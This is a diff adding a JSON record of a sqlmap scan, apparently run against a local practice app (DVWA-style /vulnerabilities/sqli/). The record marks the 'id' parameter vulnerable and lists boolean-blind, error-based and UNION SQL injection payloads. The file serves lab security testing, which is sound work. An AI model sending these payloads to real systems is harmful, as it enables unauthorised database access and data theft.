@@ -1,0 +1,19 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8081/vulnerabilities/sqli/",
+  "param": "id",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:",
+  "payloads": [
+    "Type: boolean-based blind",
+    "Payload: id=1' OR NOT 4058=4058#&Submit=Submit",
+    "Type: error-based",
+    "Payload: id=1' AND EXTRACTVALUE(9826,CONCAT(0x5c,0x71626a7871,(SELECT (ELT(9826=9826,1))),0x717a7a6b71))-- KmpL&Submit=Submit",
+    "Type: UNION query",
+    "Payload: id=1' UNION ALL SELECT CONCAT(0x71626a7871,0x725571436c70657956444b6a4f5978465961756a726d76687a6e796f736875634d6d71644559436f,0x717a7a6b71),NULL#&Submit=Submit"
+  ]
+}
